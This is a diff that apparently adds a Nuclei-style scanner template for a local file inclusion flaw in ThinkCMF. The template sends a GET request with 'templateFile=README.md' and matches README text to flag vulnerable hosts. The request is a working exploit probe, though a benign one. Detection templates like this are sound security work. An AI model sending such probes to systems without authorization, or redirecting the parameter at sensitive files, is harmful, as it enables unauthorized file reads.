@@ -1,0 +1,24 @@
+id: thinkcmf-lfi
+info:
+  name: ThinkCMF - Local File Inclusion
+  severity: high
+  tags:
+  - thinkcmf
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/?a=display&templateFile=README.md'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - ThinkCMF
+    - '## README'
+    - '## UPDATE'
+  - type: status
+    status:
+    - 200
